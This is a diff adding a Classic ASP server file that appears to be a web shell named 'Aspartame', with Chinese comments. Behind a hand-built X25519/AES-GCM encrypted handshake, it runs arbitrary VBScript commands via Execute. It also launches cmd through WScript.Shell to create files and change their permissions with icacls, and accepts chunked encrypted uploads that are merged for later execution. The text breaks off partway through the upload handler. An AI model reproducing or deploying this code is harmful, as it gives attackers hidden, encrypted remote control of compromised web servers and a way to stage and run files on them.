@@ -1,0 +1,841 @@
+<%@ Language="JScript" %>
+<script language="VBScript" runat="server">
+Dim jsOut
+Sub jsW(s)
+  jsOut = jsOut & s
+End Sub
+Function jsRun(txt)
+  jsOut = ""
+  On Error Resume Next
+  Execute Replace(txt, "Response.Write", "jsW")
+  If Err.Number <> 0 Then
+    jsOut = jsOut & "ERROR:" & Err.Description
+    Err.Clear
+  End If
+  On Error Goto 0
+  jsRun = jsOut
+End Function
+Function jsBody()
+  Dim b, i, n, c, s, buf
+  jsBody = ""
+  n = Request.TotalBytes
+  If n <= 0 Then Exit Function
+  b = Request.BinaryRead(n)
+  s = ""
+  buf = ""
+  For i = 1 To LenB(b)
+    c = AscB(MidB(b, i, 1))
+    If c <> 13 And c <> 10 Then buf = buf & Chr(c)
+    If Len(buf) >= 2048 Then
+      s = s & buf
+      buf = ""
+    End If
+  Next
+  jsBody = s & buf
+End Function
+</script>
+<%
+Server.ScriptTimeout = 60;
+// Aspartame ECDH v2 -- Classic ASP (JScript), same wire format as proto/ecdh:
+//   H2  request  = "H2" || client_u(32)
+//   OK  response = "OK" || server_u(32) || sid_hex(32) || nonce(12) || GCM(K,nonce,"OK2",aad=sid)
+//   C0  request  = "C0" || sid_hex(32) || nonce(12) || GCM(Kc,nonce,payload,aad=sid)
+//   C1  response = "C1" || nonce2(12) || GCM(Kc,nonce2,output || HMAC_tag || next_key,aad=sid)
+//   Z = X25519(sk, peer), K = HKDF-SHA256(Z, sid, "aspartame-v2", 32), AES-256-GCM.
+// The handshake keypair is cached in Application and rotated after EPH_USES uses.
+// Command code stays VBScript and is executed through the jsRun bridge above.
+
+// ==== crypto begin ====
+function bstr(n) { return n > 0 ? new Array(n + 1).join("\u0000") : ""; }
+function uch(s, i) { return s.charCodeAt(i) & 255; }
+function b2s(a) { var i, o = []; for (i = 0; i < a.length; i++) o.push(String.fromCharCode(a[i] & 255)); return o.join(""); }
+function hexEn(s) {
+  var h = "0123456789abcdef", i, b, o = [];
+  for (i = 0; i < s.length; i++) { b = s.charCodeAt(i) & 255; o.push(h.charAt(b >> 4)); o.push(h.charAt(b & 15)); }
+  return o.join("");
+}
+function hexDe(h) { var i, o = []; for (i = 0; i + 1 < h.length; i += 2) o.push(parseInt(h.substr(i, 2), 16)); return b2s(o); }
+
+var B64T = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+var B64V = null;
+function b64init() {
+  var i;
+  if (B64V) return;
+  B64V = [];
+  for (i = 0; i < 256; i++) B64V[i] = 0;
+  for (i = 0; i < 64; i++) B64V[B64T.charCodeAt(i) & 255] = i;
+}
+function b64enc(s) {
+  b64init();
+  var i, n = s.length, c1, c2, c3, o = [];
+  for (i = 0; i < n; i += 3) {
+    c1 = s.charCodeAt(i) & 255;
+    c2 = (i + 1 < n) ? (s.charCodeAt(i + 1) & 255) : 0;
+    c3 = (i + 2 < n) ? (s.charCodeAt(i + 2) & 255) : 0;
+    o.push(B64T.charAt(c1 >> 2));
+    o.push(B64T.charAt(((c1 & 3) << 4) | (c2 >> 4)));
+    o.push((i + 1 < n) ? B64T.charAt(((c2 & 15) << 2) | (c3 >> 6)) : "=");
+    o.push((i + 2 < n) ? B64T.charAt(c3 & 63) : "=");
+  }
+  return o.join("");
+}
+function b64dec(t) {
+  b64init();
+  t = t.replace(/[ \t\r\n]/g, "");
+  var i, v, pad = t.indexOf("="), n = pad < 0 ? t.length : pad, o = [];
+  for (i = 0; i + 3 < n; i += 4) {
+    v = (B64V[t.charCodeAt(i) & 255] << 18) | (B64V[t.charCodeAt(i + 1) & 255] << 12) |
+        (B64V[t.charCodeAt(i + 2) & 255] << 6) | B64V[t.charCodeAt(i + 3) & 255];
+    o.push(String.fromCharCode((v >>> 16) & 255, (v >>> 8) & 255, v & 255));
+  }
+  if (n - i >= 2) {
+    v = (B64V[t.charCodeAt(i) & 255] << 10) | (B64V[t.charCodeAt(i + 1) & 255] << 4);
+    if (n - i == 3) {
+      v |= B64V[t.charCodeAt(i + 2) & 255] >>> 2;
+      o.push(String.fromCharCode((v >>> 8) & 255, v & 255));
+    } else o.push(String.fromCharCode((v >>> 8) & 255));
+  }
+  return o.join("");
+}
+
+var SHA_K = [
+  0x428a2f98, 0x71374491, 0xb5c0fbcf, 0xe9b5dba5, 0x3956c25b, 0x59f111f1, 0x923f82a4, 0xab1c5ed5,
+  0xd807aa98, 0x12835b01, 0x243185be, 0x550c7dc3, 0x72be5d74, 0x80deb1fe, 0x9bdc06a7, 0xc19bf174,
+  0xe49b69c1, 0xefbe4786, 0x0fc19dc6, 0x240ca1cc, 0x2de92c6f, 0x4a7484aa, 0x5cb0a9dc, 0x76f988da,
+  0x983e5152, 0xa831c66d, 0xb00327c8, 0xbf597fc7, 0xc6e00bf3, 0xd5a79147, 0x06ca6351, 0x14292967,
+  0x27b70a85, 0x2e1b2138, 0x4d2c6dfc, 0x53380d13, 0x650a7354, 0x766a0abb, 0x81c2c92e, 0x92722c85,
+  0xa2bfe8a1, 0xa81a664b, 0xc24b8b70, 0xc76c51a3, 0xd192e819, 0xd6990624, 0xf40e3585, 0x106aa070,
+  0x19a4c116, 0x1e376c08, 0x2748774c, 0x34b0bcb5, 0x391c0cb3, 0x4ed8aa4a, 0x5b9cca4f, 0x682e6ff3,
+  0x748f82ee, 0x78a5636f, 0x84c87814, 0x8cc70208, 0x90befffa, 0xa4506ceb, 0xbef9a3f7, 0xc67178f2
+];
+function u32s(x) { return String.fromCharCode((x >>> 24) & 255, (x >>> 16) & 255, (x >>> 8) & 255, x & 255); }
+function sha256(s) {
+  var h0 = 0x6a09e667 | 0, h1 = 0xbb67ae85 | 0, h2 = 0x3c6ef372 | 0, h3 = 0xa54ff53a | 0,
+      h4 = 0x510e527f | 0, h5 = 0x9b05688c | 0, h6 = 0x1f83d9ab | 0, h7 = 0x5be0cd19 | 0;
+  var ml = s.length, pad = (ml + 1) % 64, zeros = (pad <= 56) ? (56 - pad) : (120 - pad);
+  var bits = ml * 8;
+  var m = s + String.fromCharCode(0x80) + bstr(zeros) + String.fromCharCode(0, 0, 0, 0) +
+          String.fromCharCode((bits >>> 24) & 255, (bits >>> 16) & 255, (bits >>> 8) & 255, bits & 255);
+  if (m.length % 64) m += bstr(64 - (m.length % 64));
+  var w = new Array(64), i, j, a, b, c, d, e, f, g, h, s0, s1, ch, maj, t1, t2;
+  for (i = 0; i < m.length; i += 64) {
+    for (j = 0; j < 16; j++) {
+      w[j] = ((m.charCodeAt(i + j * 4) & 255) << 24) | ((m.charCodeAt(i + j * 4 + 1) & 255) << 16) |
+             ((m.charCodeAt(i + j * 4 + 2) & 255) << 8) | (m.charCodeAt(i + j * 4 + 3) & 255);
+    }
+    for (j = 16; j < 64; j++) {
+      s0 = ((w[j - 15] >>> 7) | (w[j - 15] << 25)) ^ ((w[j - 15] >>> 18) | (w[j - 15] << 14)) ^ (w[j - 15] >>> 3);
+      s1 = ((w[j - 2] >>> 17) | (w[j - 2] << 15)) ^ ((w[j - 2] >>> 19) | (w[j - 2] << 13)) ^ (w[j - 2] >>> 10);
+      w[j] = (w[j - 16] + s0 + w[j - 7] + s1) | 0;
+    }
+    a = h0; b = h1; c = h2; d = h3; e = h4; f = h5; g = h6; h = h7;
+    for (j = 0; j < 64; j++) {
+      s1 = ((e >>> 6) | (e << 26)) ^ ((e >>> 11) | (e << 21)) ^ ((e >>> 25) | (e << 7));
+      ch = (e & f) ^ ((~e) & g);
+      t1 = (h + s1 + ch + SHA_K[j] + w[j]) | 0;
+      s0 = ((a >>> 2) | (a << 30)) ^ ((a >>> 13) | (a << 19)) ^ ((a >>> 22) | (a << 10));
+      maj = (a & b) ^ (a & c) ^ (b & c);
+      t2 = (s0 + maj) | 0;
+      h = g; g = f; f = e; e = (d + t1) | 0; d = c; c = b; b = a; a = (t1 + t2) | 0;
+    }
+    h0 = (h0 + a) | 0; h1 = (h1 + b) | 0; h2 = (h2 + c) | 0; h3 = (h3 + d) | 0;
+    h4 = (h4 + e) | 0; h5 = (h5 + f) | 0; h6 = (h6 + g) | 0; h7 = (h7 + h) | 0;
+  }
+  return u32s(h0) + u32s(h1) + u32s(h2) + u32s(h3) + u32s(h4) + u32s(h5) + u32s(h6) + u32s(h7);
+}
+function hmac(key, data) {
+  var k = key, ip = [], op = [], i, b;
+  if (k.length > 64) k = sha256(k);
+  k = k + bstr(64 - k.length);
+  for (i = 0; i < 64; i++) {
+    b = k.charCodeAt(i) & 255;
+    ip.push(String.fromCharCode(b ^ 0x36));
+    op.push(String.fromCharCode(b ^ 0x5c));
+  }
+  return sha256(op.join("") + sha256(ip.join("") + data));
+}
+function hkdf(ikm, salt, info, len) {
+  var prk, out = "", t = "", i = 1;
+  if (salt.length == 0) salt = bstr(32);
+  prk = hmac(salt, ikm);
+  while (out.length < len) { t = hmac(prk, t + info + String.fromCharCode(i)); out += t; i++; }
+  return out.substr(0, len);
+}
+
+{{ECDH_DATAPLANE}}
+function ctEq(a, b) {
+  var i, d = 0;
+  if (a.length != b.length) return false;
+  for (i = 0; i < a.length; i++) d |= (a.charCodeAt(i) ^ b.charCodeAt(i)) & 255;
+  return d == 0;
+}
+
+var gXReady = false, gXP = [], gXP2 = [], gXPow2 = [1, 2, 4, 8, 16, 32, 64, 128];
+function xInit() {
+  var i;
+  if (gXReady) return;
+  gXP = [65517, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 32767];
+  gXP2 = [65498, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535, 65535];
+  gXReady = true;
+}
+function xzero() { var a = [], i; for (i = 0; i < 16; i++) a.push(0); return a; }
+function xone() { var a = xzero(); a[0] = 1; return a; }
+function xfrom(b) {
+  var a = [], i;
+  for (i = 0; i < 16; i++) a.push((b.charCodeAt(2 * i) & 255) + 256 * (b.charCodeAt(2 * i + 1) & 255));
+  return a;
+}
+function xto(a) {
+  var t = xcond(xcond(a)), i, o = [];
+  for (i = 0; i < 16; i++) o.push(String.fromCharCode(t[i] - Math.floor(t[i] / 256) * 256, Math.floor(t[i] / 256)));
+  return o.join("");
+}
+function xfold(t, c) {
+  var i, s, u, guard = 0;
+  while (c != 0) {
+    guard++;
+    if (guard > 8) return;
+    s = t[0] + 38 * c;
+    t[0] = s - Math.floor(s / 65536) * 65536;
+    c = Math.floor(s / 65536);
+    i = 1;
+    while (c != 0 && i < 16) {
+      u = t[i] + c;
+      t[i] = u - Math.floor(u / 65536) * 65536;
+      c = Math.floor(u / 65536);
+      i++;
+    }
+  }
+}
+function xadd(a, b) {
+  var t = xzero(), i, s, c = 0;
+  for (i = 0; i < 16; i++) {
+    s = a[i] + b[i] + c;
+    t[i] = s - Math.floor(s / 65536) * 65536;
+    c = Math.floor(s / 65536);
+  }
+  xfold(t, c);
+  return t;
+}
+function xsub(a, b) {
+  var t = xzero(), i, s, br = 0, c;
+  xInit();
+  for (i = 0; i < 16; i++) {
+    s = a[i] - b[i] - br;
+    if (s < 0) { s += 65536; br = 1; } else br = 0;
+    t[i] = s;
+  }
+  if (br) {
+    c = 0;
+    for (i = 0; i < 16; i++) {
+      s = t[i] + gXP2[i] + c;
+      t[i] = s - Math.floor(s / 65536) * 65536;
+      c = Math.floor(s / 65536);
+    }
+  }
+  return t;
+}
+function xreduce(acc) {
+  var t = [], i, s, c = 0;
+  for (i = 0; i < 16; i++) t.push(acc[i] + 38 * acc[i + 16]);
+  for (i = 0; i < 16; i++) {
+    s = t[i] + c;
+    t[i] = s - Math.floor(s / 65536) * 65536;
+    c = Math.floor(s / 65536);
+  }
+  xfold(t, c);
+  return t;
+}
+function xmul(a, b) {
+  var acc = [], i, j, ai, bj;
+  for (i = 0; i < 32; i++) acc.push(0);
+  for (i = 0; i < 16; i++) {
+    ai = a[i];
+    if (ai) for (j = 0; j < 16; j++) { bj = b[j]; if (bj) acc[i + j] += ai * bj; }
+  }
+  return xreduce(acc);
+}
+function xsqr(a) {
+  var acc = [], i, j, ai;
+  for (i = 0; i < 32; i++) acc.push(0);
+  for (i = 0; i < 16; i++) { ai = a[i]; acc[2 * i] += ai * ai; }
+  for (i = 0; i < 16; i++) {
+    ai = a[i];
+    if (ai) for (j = i + 1; j < 16; j++) { if (a[j]) acc[i + j] += 2 * ai * a[j]; }
+  }
+  return xreduce(acc);
+}
+function xsmall(a, k) {
+  var t = [], i, s, c = 0;
+  xInit();
+  for (i = 0; i < 16; i++) {
+    s = a[i] * k + c;
+    t.push(s - Math.floor(s / 65536) * 65536);
+    c = Math.floor(s / 65536);
+  }
+  xfold(t, c);
+  return t;
+}
+function xcond(a) {
+  var t = [], i, s, br = 0;
+  xInit();
+  for (i = 0; i < 16; i++) {
+    s = a[i] - gXP[i] - br;
+    if (s < 0) { s += 65536; br = 1; } else br = 0;
+    t.push(s);
+  }
+  return br ? a : t;
+}
+function xsqrn(a, n) { var i, r = a; for (i = 1; i <= n; i++) r = xsqr(r); return r; }
+function xinv(z) {
+  var z2 = xsqr(z), z8 = xsqrn(z2, 2), z9 = xmul(z8, z), z11 = xmul(z9, z2), z22 = xsqr(z11),
+      z50 = xmul(z22, z9), t, t105, t2010, t4020, t5010, t10040, t200100, t25050;
+  t = xmul(xsqrn(z50, 5), z50);
+  t105 = t;
+  t = xmul(xsqrn(t, 10), t105);
+  t2010 = t;
+  t = xmul(xsqrn(t, 20), t2010);
+  t4020 = t;
+  t = xmul(xsqrn(t, 10), t105);
+  t5010 = t;
+  t = xmul(xsqrn(t, 50), t5010);
+  t10040 = t;
+  t = xmul(xsqrn(t, 100), t10040);
+  t200100 = t;
+  t = xmul(xsqrn(t, 50), t5010);
+  t25050 = t;
+  return xmul(xsqrn(t25050, 5), z11);
+}
+function xcswap(sel, a, b) {
+  var i, m = -sel, t;
+  for (i = 0; i < 16; i++) {
+    t = (a[i] ^ b[i]) & m;
+    a[i] ^= t;
+    b[i] ^= t;
+  }
+}
+function xclamp(kb) {
+  var k0 = (kb.charCodeAt(0) & 255) & 248, k31 = ((kb.charCodeAt(31) & 255) & 127) | 64;
+  return String.fromCharCode(k0) + kb.substr(1, 30) + String.fromCharCode(k31);
+}
+function xladder(kb, ub) {
+  var kk = xclamp(kb), uu = ub.substr(0, 31) + String.fromCharCode((ub.charCodeAt(31) & 255) & 127);
+  var x1 = xfrom(uu), x2 = xone(), z2 = xzero(), x3 = xfrom(uu), z3 = xone();
+  var swap = 0, t, kt, bv, A, AA, Bv, BB, E, C, D, DA, CB, x2n, z2n, x3n, z3n;
+  xInit();
+  for (t = 254; t >= 0; t--) {
+    bv = kk.charCodeAt((t / 8) | 0) & 255;
+    kt = (bv >> (t % 8)) & 1;
+    swap ^= kt;
+    xcswap(swap, x2, x3);
+    xcswap(swap, z2, z3);
+    swap = kt;
+    A = xadd(x2, z2); AA = xsqr(A);
+    Bv = xsub(x2, z2); BB = xsqr(Bv);
+    E = xsub(AA, BB);
+    C = xadd(x3, z3); D = xsub(x3, z3);
+    DA = xmul(D, A); CB = xmul(C, Bv);
+    x3n = xsqr(xadd(DA, CB));
+    z3n = xmul(x1, xsqr(xsub(DA, CB)));
+    x2n = xmul(AA, BB);
+    z2n = xmul(E, xadd(AA, xsmall(E, 121665)));
+    x2 = x2n; z2 = z2n; x3 = x3n; z3 = z3n;
+  }
+  xcswap(swap, x2, x3);
+  xcswap(swap, z2, z3);
+  return [x2, z2];
+}
+function x25519(kb, ub) {
+  var p = xladder(kb, ub), px = p[0], pz = p[1];
+  return xto(xmul(px, xinv(pz)));
+}
+function xpair(kb, ub) {
+  var base = String.fromCharCode(9) + bstr(31);
+  var p1 = xladder(kb, base), p2 = xladder(kb, ub);
+  var x1 = p1[0], z1 = p1[1], x2 = p2[0], z2 = p2[1];
+  var ti = xinv(xmul(z1, z2));
+  return { pub: xto(xmul(x1, xmul(ti, z2))), shared: xto(xmul(x2, xmul(ti, z1))) };
+}
+function randBytes(n) {
+  var hexs = "", guard = 0, g = "", i, ch, t;
+  while (hexs.length < n * 2 && guard < 64) {
+    guard++;
+    try { g = "" + Server.CreateObject("Scriptlet.TypeLib").GUID; } catch (e) { g = ""; }
+    for (i = 0; i < g.length; i++) {
+      ch = g.charAt(i);
+      if ("0123456789abcdefABCDEF".indexOf(ch) >= 0) hexs += ch;
+    }
+  }
+  if (hexs.length < n * 2) {
+    t = sha256("seed:" + (new Date()).getTime() + ":" + Math.random());
+    while (hexs.length < n * 2) { hexs += hexEn(t); t = sha256(t); }
+  }
+  return hexDe(hexs.substr(0, n * 2));
+}
+// ==== crypto end ====
+
+var HMAC_B64 = "{{HMAC_KEY_B64}}";
+var APP_STATE = "aspa_r26";
+var APP_BULK = "aspa_bulk_";
+var BULK_TTL = 3600;
+var APP_EPH = "aspa_eph";
+var EPH_USES = 4;
+var MAX_USES = 128;
+var TTL_SEC = 300;
+var ACK = "OK2";
+var hmacKey = b64dec(HMAC_B64);
+if (!hmacKey || hmacKey.length != 32) fail("bad hmac key");
+
+function nowSec() { return Math.floor((new Date()).getTime() / 1000); }
+function isEmp(v) { return v === undefined || v === null || v === ""; }
+
+// 帧来源：JScript 壳优先用表单字段 d（ASP 原生解析，比逐字节读 body 快）；
+// 其余情况（未升级的客户端、curl 调试）由 VBScript 桥接读原始 body。
+function bodyText() {
+  var ct = "" + Request.ServerVariables("CONTENT_TYPE"), s = "";
+  if (ct.indexOf("application/x-www-form-urlencoded") >= 0) {
+    try { s = "" + Request.Form("d"); } catch (e) { s = ""; }
+    return s;
+  }
+  try { s = "" + jsBody(); } catch (e2) { s = ""; }
+  return s;
+}
+function emit(txt) {
+  Response.Clear();
+  Response.ContentType = "application/octet-stream";
+  Response.AddHeader("Cache-Control", "no-store");
+  Response.AddHeader("Connection", "close");
+  Response.Write(txt + "\r\n");
+  Response.Flush();
+  Response.End();
+}
+function reject(code, why) {
+  Response.Clear();
+  Response.ContentType = "text/plain";
+  try { Response.Status = code + " Error"; }
+  catch (e) { Response.Status = "500 Session Expired"; Response.Write("session expired"); Response.End(); return; }
+  if (why) Response.Write("R" + code + ":" + why);
+  Response.End();
+}
+function fail(msg) {
+  Response.Clear();
+  Response.Status = "500 Internal Server Error";
+  Response.ContentType = "text/plain";
+  Response.Write("ASPA_ECDH_ERROR|" + msg);
+  Response.End();
+}
+// 会话按 sid 分键存放：并行上传的多个 lane 各自握手，互不覆盖。
+function sessKey(sidHex) { return APP_STATE + "_" + sidHex; }
+function sessReadRaw(sidHex) {
+  var v, parts;
+  v = Application(sessKey(sidHex));
+  if (isEmp(v)) return null;
+  v = "" + v;
+  if (!v.length) return null;
+  parts = v.split("|");
+  if (parts.length != 6) return null;
+  if (parts[5] == "-") parts[5] = "";
+  if (parts[0] != sidHex) return null;
+  if (parts[1].length != 64) return null;
+  if (parts[2].length && parts[2].length != 64) return null;
+  if (!parts[3].length || isNaN(parseInt(parts[3], 10)) || isNaN(parseInt(parts[4], 10))) return null;
+  if (parseInt(parts[3], 10) <= 0) return null;
+  if ((nowSec() - parseInt(parts[4], 10)) > TTL_SEC) { sessDropRaw(sidHex); return null; }
+  return parts;
+}
+function sessRead(sidHex) {
+  var r;
+  Application.Lock();
+  r = sessReadRaw(sidHex);
+  Application.Unlock();
+  return r;
+}
+function sessWriteRaw(sidHex, curHex, prevHex, uses, nonces) {
+  Application(sessKey(sidHex)) = sidHex + "|" + curHex + "|" + prevHex + "|" + uses + "|" + nowSec() + "|" + nonces;
+}
+function sessDropRaw(sidHex) {
+  try { Application.Contents.Remove(sessKey(sidHex)); } catch (e) { try { Application(sessKey(sidHex)) = ""; } catch (e2) {} }
+}
+
+// cleanSessions 清理过期/超量的会话键（调用方需持有 Application.Lock）。
+// 上限 16 个：默认通道 + 并行上传 lane（4）+ 其他工具操作，足够且不会让
+// Application 无限增长。超量时按最后使用时间淘汰最旧的。
+function cleanSessions() {
+  var e, k, v, p2, i, drop = [], live = [], maxSess = 16;
+  try { e = new Enumerator(Application.Contents); } catch (ex) { return; }
+  for (; !e.atEnd(); e.moveNext()) {
+    k = "" + e.item();
+    if (k.indexOf(APP_STATE + "_") != 0) continue;
+    v = "" + Application(k);
+    p2 = v.split("|");
+    if (p2.length != 6 || isNaN(parseInt(p2[4], 10)) ||
+        (nowSec() - parseInt(p2[4], 10)) > TTL_SEC * 2) {
+      drop.push(k);
+    } else {
+      live.push([parseInt(p2[4], 10), k]);
+    }
+  }
+  for (i = 0; i < drop.length; i++) {
+    try { Application.Contents.Remove(drop[i]); } catch (e1) {}
+  }
+  live.sort(function(a, b) { return a[0] - b[0]; });
+  while (live.length >= maxSess) {
+    try { Application.Contents.Remove(live.shift()[1]); } catch (e2) {}
+  }
+}
+function ephLoad() {
+  var v, parts, n;
+  Application.Lock();
+  v = Application(APP_EPH);
+  Application.Unlock();
+  if (isEmp(v)) return null;
+  v = "" + v;
+  parts = v.split("|");
+  if (parts.length != 3) return null;
+  if (parts[0].length != 64 || parts[1].length != 64) return null;
+  n = parseInt(parts[2], 10);
+  if (isNaN(n) || n >= EPH_USES) return null;
+  return [hexDe(parts[0]), hexDe(parts[1]), n];
+}
+function utf8(s) {
+  var i, c, d, cp, o = [];
+  for (i = 0; i < s.length; i++) {
+    c = s.charCodeAt(i);
+    if (c < 128) o.push(String.fromCharCode(c));
+    else if (c < 2048) o.push(String.fromCharCode(192 | (c >> 6), 128 | (c & 63)));
+    else if (c >= 0xD800 && c <= 0xDBFF && i + 1 < s.length) {
+      d = s.charCodeAt(i + 1);
+      if (d >= 0xDC00 && d <= 0xDFFF) {
+        cp = 65536 + ((c - 0xD800) << 10) + (d - 0xDC00);
+        o.push(String.fromCharCode(240 | (cp >> 18), 128 | ((cp >> 12) & 63), 128 | ((cp >> 6) & 63), 128 | (cp & 63)));
+        i++;
+      } else o.push(String.fromCharCode(224 | (c >> 12), 128 | ((c >> 6) & 63), 128 | (c & 63)));
+    } else o.push(String.fromCharCode(224 | (c >> 12), 128 | ((c >> 6) & 63), 128 | (c & 63)));
+  }
+  return o.join("");
+}
+
+
+// ---- 大块原生上传（ASP bulk）----
+// 客户端先用加密命令 U0 注册 token/path/keys，随后每个分块走普通 POST：
+//   ?ub=<token>&w=<worker>&iv=<hex>   body: AES-256-CBC 密文
+// 壳侧：原生 .NET AES-CBC 解密 -> ADODB 二进制落盘。U0 时先用 cmd 预建最终文件
+// （ADODB 以 IUSR 身份写出的分块，应用池的 copy/type 读不到），U8 在壳内用 ADODB
+// 合并并覆盖该文件，保留 cmd 创建的 ACL。
+// 不把文件路径/密钥放进 URL；分块文件名是 <dir>/.u<token>_w<worker>.bin。
+
+function bulkCleanup() {
+  var e, k, token, ts, drop = [], seen = {}, count = 0, t, minTok, minTs;
+  try { e = new Enumerator(Application.Contents); } catch (ex) { return; }
+  for (; !e.atEnd(); e.moveNext()) {
+    k = "" + e.item();
+    if (k.indexOf(APP_BULK + "t_") != 0) continue;
+    token = k.substr((APP_BULK + "t_").length);
+    ts = parseInt("" + Application(k), 10);
+    if (!ts || (nowSec() - ts) > BULK_TTL) drop.push(token);
+    else { seen[token] = ts; count++; }
+  }
+  while (count > 32) {
+    minTok = null; minTs = 1e18;
+    for (t in seen) { if (seen[t] < minTs) { minTs = seen[t]; minTok = t; } }
+    if (!minTok) break;
+    drop.push(minTok); delete seen[minTok]; count--;
+  }
+  for (var i = 0; i < drop.length; i++) {
+    try { Application.Contents.Remove(APP_BULK + "e_" + drop[i]); } catch (x1) {}
+    try { Application.Contents.Remove(APP_BULK + "m_" + drop[i]); } catch (x2) {}
+    try { Application.Contents.Remove(APP_BULK + "p_" + drop[i]); } catch (x3) {}
+    try { Application.Contents.Remove(APP_BULK + "t_" + drop[i]); } catch (x4) {}
+  }
+}
+
+// bulkPrepare 先用 cmd（应用池身份）预建最终文件，并把修改权限授予 IUSR：
+// ADODB 以 IUSR 身份写出的分块对应用池不可读（copy/type/icacls 都会 Access denied），
+// 因此最终文件必须由 cmd 创建，ADODB 只做覆盖写，保留 cmd 创建的 ACL。
+function bulkPrepare(path) {
+  var p = path.split("/").join("\\");
+  var q = String.fromCharCode(34);
+  try {
+    var sh = Server.CreateObject("WScript.Shell");
+    var rc = sh.Run("cmd /c if exist " + q + p + q + " (exit /b 0) else (type nul > " + q + p + q + ")", 0, true);
+    if (rc != 0) return false;
+    sh.Run("cmd /c attrib -r " + q + p + q + " >nul 2>&1", 0, true);
+    sh.Run("cmd /c icacls " + q + p + q + " /grant *S-1-5-17:(M) *S-1-5-32-568:(R) >nul 2>&1", 0, true);
+    return true;
+  } catch (eP) {
+    return false;
+  }
+}
+
+// bulkDeleteParts 用 FSO（IUSR）删除本 token 的分块；cmd 删不掉 ADODB 写出的文件。
+function bulkDeleteParts(token, path) {
+  var slash = path.lastIndexOf("/");
+  var dir = slash >= 0 ? path.substr(0, slash + 1) : "";
+  if (!dir) return;
+  var dirB = dir.split("/").join("\\");
+  var prefix = ".u" + token + "_";
+  var fso, folder, e, dels = [], i;
+  try {
+    fso = Server.CreateObject("Scripting.FileSystemObject");
+    folder = fso.GetFolder(dirB);
+    e = new Enumerator(folder.Files);
+    for (; !e.atEnd(); e.moveNext()) {
+      var f = e.item();
+      if (("" + f.Name).substr(0, prefix.length) == prefix) dels.push("" + f.Path);
+    }
+    for (i = 0; i < dels.length; i++) {
+      try { fso.DeleteFile(dels[i], true); } catch (xD) {}
+    }
+  } catch (eF) {}
+}
+
+function bulkRegister(plain) {
+  if (plain.length < 100) return "ERR";
+  var token = plain.substr(2, 32);
+  if (!/^[0-9a-f]{32}$/.test(token)) return "ERR";
+  var encKey = plain.substr(34, 32), macKey = plain.substr(66, 32);
+  var plen = (plain.charCodeAt(98) << 8) | plain.charCodeAt(99);
+  if (plen <= 0 || plen > 1024 || plain.length < 100 + plen) return "ERR";
+  var path = plain.substr(100, plen);
+  if (path.indexOf("\r") >= 0 || path.indexOf("\n") >= 0 || path.indexOf("\0") >= 0) return "ERR";
+  if (path.indexOf("\"") >= 0) return "ERR";
+  if (!bulkPrepare(path)) return "ERR";
+  Application.Lock();
+  bulkCleanup();
+  Application(APP_BULK + "e_" + token) = b64enc(encKey);
+  Application(APP_BULK + "m_" + token) = b64enc(macKey);
+  Application(APP_BULK + "p_" + token) = path;
+  Application(APP_BULK + "t_" + token) = "" + nowSec();
+  Application.Unlock();
+  return "OK";
+}
+
+function bulkUnregister(plain) {
+  var token = plain.substr(2, 32);
+  if (!/^[0-9a-f]{32}$/.test(token)) return "ERR";
+  var path = "" + Application(APP_BULK + "p_" + token);
+  Application.Lock();
+  try { Application.Contents.Remove(APP_BULK + "e_" + token); } catch (e1) {}
+  try { Application.Contents.Remove(APP_BULK + "m_" + token); } catch (e2) {}
+  try { Application.Contents.Remove(APP_BULK + "p_" + token); } catch (e3) {}
+  try { Application.Contents.Remove(APP_BULK + "t_" + token); } catch (e4) {}
+  Application.Unlock();
+  bulkDeleteParts(token, path);
+  return "OK";
+}
+
+// bulkMerge 在壳内用 ADODB 合并分块（与 bulkHandle 同一 IUSR 身份，能读自己写的 part），
+// 写入 bulkPrepare 预建的最终文件后保留其 ACL，cmd/certutil/执行器才能读取。
+function bulkMerge(plain) {
+  var token = plain.substr(2, 32);
+  if (!/^[0-9a-f]{32}$/.test(token)) return "ERR";
+  var path = "" + Application(APP_BULK + "p_" + token);
+  var ts = parseInt("" + Application(APP_BULK + "t_" + token), 10);
+  if (!path || !ts || (nowSec() - ts) > BULK_TTL) return "ERR";
+  var slash = path.lastIndexOf("/");
+  var dir = slash >= 0 ? path.substr(0, slash + 1) : "";
+  var finalB = path.split("/").join("\\");
+  var fso = null, dst = null, src = null, w, pb, total = 0;
+  try {
+    fso = Server.CreateObject("Scripting.FileSystemObject");
+    if (!fso.FileExists(finalB)) return "FAIL: merge: final not prepared";
+    dst = Server.CreateObject("ADODB.Stream");
+    dst.Type = 1; dst.Open();
+    for (w = 0; w < 4; w++) {
+      pb = (dir + ".u" + token + "_w" + w + ".bin").split("/").join("\\");
+      if (!fso.FileExists(pb)) continue;
+      src = Server.CreateObject("ADODB.Stream");
+      src.Type = 1; src.Open(); src.LoadFromFile(pb);
+      while (!src.EOS) dst.Write(src.Read(65536));
+      src.Close(); src = null;
+    }
+    total = dst.Size;
+    if (total <= 0) { dst.Close(); dst = null; return "FAIL: merge: empty"; }
+    dst.SaveToFile(finalB, 2);
+    dst.Close(); dst = null;
+  } catch (eM) {
+    try { if (src) src.Close(); } catch (x1) {}
+    try { if (dst) dst.Close(); } catch (x2) {}
+    return "FAIL: merge: " + (eM.description || eM.message);
+  }
+  // 尽力确保应用池能读取/执行最终文件；失败不掩盖合并结果，由客户端 hash 校验兜底。
+  try {
+    var sh = Server.CreateObject("WScript.Shell");
+    var q = String.fromCharCode(34);
+    sh.Run("cmd /c icacls " + q + finalB + q + " /grant *S-1-5-32-568:(R) *S-1-5-17:(R) >nul 2>&1", 0, true);
+  } catch (x3) {}
+  bulkDeleteParts(token, path);
+  return "OK:" + total;
+}
+
+// bin -> SAFEARRAY(byte)，供 .NET COM 使用（iso-8859-1 保证 0..255 逐字节）。
+function aspBinToArr(bin) {
+  var stm = Server.CreateObject("ADODB.Stream");
+  stm.Type = 2; stm.Charset = "iso-8859-1"; stm.Open();
+  stm.WriteText(bin);
+  stm.Position = 0; stm.Type = 1;
+  var arr = stm.Read();
+  stm.Close();
+  return arr;
+}
+
+
+function bulkReply(code, text) {
+  Response.Clear();
+  Response.Status = code;
+  Response.ContentType = "text/plain";
+  Response.Write(text);
+  Response.Flush();
+  Response.End();
+}
+
+function bulkHandle() {
+  var token = "" + Request.QueryString("ub");
+  var wS = "" + Request.QueryString("w");
